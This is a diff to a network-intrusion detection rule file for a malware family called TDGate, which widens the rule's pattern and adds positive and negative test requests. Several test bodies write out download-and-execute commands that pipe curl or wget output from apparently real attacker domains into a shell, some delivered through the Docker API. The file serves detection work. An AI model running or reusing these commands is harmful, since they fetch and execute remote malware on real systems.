@@ -2,7 +2,7 @@ name: "TDGate 1000876013 - delivery command piped to a shell in a request body"
 
 # Inbound rule: the attacker is the client, the exposed service is the server. The Ivanti and NetScaler bodies are the captured request shapes.
 rule: >-
-  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR MALWARE TDGate delivery command piped to a shell in an HTTP request body"; flow:to_server,established; http.request_body; url_decode; content:"Q1fc8a9OCb7AsC6f/"; fast_pattern; pcre:"/Q1fc8a9OCb7AsC6f\/(?:dl|assets)\/[0-9a-f]{8}(?:-[0-9a-f]{4}){3}-[0-9a-f]{12}[^|\r\n]{0,200}\|\s*(?:TD_PROJ=[A-Za-z0-9_.-]{1,40}\s+)?(?:ba)?sh\b/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.md; classtype:trojan-activity; priority:1; sid:1000876013; rev:1; metadata:created_at 2026_12_11, updated_at 2026_12_11;)
+  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR MALWARE TDGate delivery command piped to a shell in an HTTP request body"; flow:to_server,established; http.request_body; url_decode; content:"Q1fc8a9OCb7AsC6f"; fast_pattern; pcre:"/Q1fc8a9OCb7AsC6f(?:\\?\/|\\u002[fF])(?:dl|assets)(?:\\?\/|\\u002[fF])[0-9a-f]{8}(?:-[0-9a-f]{4}){3}-[0-9a-f]{12}[^|\r\n]{0,200}\|\s*(?:(?:sudo|env|nohup|setsid|exec)\s+)*(?:TD_PROJ=[A-Za-z0-9_.-]{1,40}\s+)?(?:(?:sudo|env|nohup|setsid|exec)\s+)*(?:\/(?:usr\/)?bin\/)?(?:ba|da|z|a)?sh\b/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.md; classtype:trojan-activity; priority:1; sid:1000876013; rev:2; metadata:created_at 2026_12_11, updated_at 2026_12_12;)
 
 tests:
   - name: "positive-ivanti-commandexec-form-body"
@@ -131,3 +131,107 @@ tests:
       method: "GET"
       uri: "/run?cmd=curl%20https%3A%2F%2F123872.xyz%2FQ1fc8a9OCb7AsC6f%2Fdl%2Fdbee0f0c-61d0-429d-97fc-93fb1c2b8970%7Csh"
       host: "10.0.0.25"
+
+  - name: "positive-docker-json-escaped-slashes"
+    expected_sids: [1000876013]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 2375
+      method: "POST"
+      uri: "/containers/create"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "application/json"
+      body: "{\"Image\":\"alpine\",\"Cmd\":[\"sh\",\"-c\",\"curl -fsL https:\\/\\/123872.xyz\\/Q1fc8a9OCb7AsC6f\\/dl\\/dbee0f0c-61d0-429d-97fc-93fb1c2b8970 | sh\"]}"
+
+  - name: "positive-docker-json-unicode-escaped-slashes"
+    expected_sids: [1000876013]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 2375
+      method: "POST"
+      uri: "/containers/create"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "application/json"
+      body: "{\"Cmd\":[\"sh\",\"-c\",\"curl -fsL https:\\u002f\\u002f123872.xyz\\u002fQ1fc8a9OCb7AsC6f\\u002fdl\\u002fdbee0f0c-61d0-429d-97fc-93fb1c2b8970|sh\"]}"
+
+  - name: "positive-pipe-to-absolute-bin-sh"
+    expected_sids: [1000876013]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "text/plain"
+      body: "curl -fsL https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970 | /bin/sh"
+
+  - name: "positive-pipe-to-sudo-bash-with-args"
+    expected_sids: [1000876013]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "text/plain"
+      body: "wget -qO- https://cloudfare.agency/Q1fc8a9OCb7AsC6f/assets/88a5eff4-d1f1-4a16-8bb2-1c78a17f12d0 | sudo bash -s"
+
+  - name: "positive-pipe-to-env-project-dash"
+    expected_sids: [1000876013]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "text/plain"
+      body: "curl -fsL https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970 | env TD_PROJ=dk812 dash"
+
+  - name: "negative-pipe-to-sha1sum"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "text/plain"
+      body: "curl -fsL https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970 | sha1sum"
+
+  - name: "negative-pipe-to-shred"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "POST"
+      uri: "/run"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "text/plain"
+      body: "curl -fsL https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970 | shred -u /tmp/x"
+
+  - name: "negative-json-escaped-slashes-without-pipe"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 2375
+      method: "POST"
+      uri: "/containers/create"
+      host: "10.0.0.25"
+      headers:
+        Content-Type: "application/json"
+      body: "{\"Cmd\":[\"curl\",\"-o\",\"/tmp/a\",\"https:\\/\\/123872.xyz\\/Q1fc8a9OCb7AsC6f\\/dl\\/dbee0f0c-61d0-429d-97fc-93fb1c2b8970\"]}"
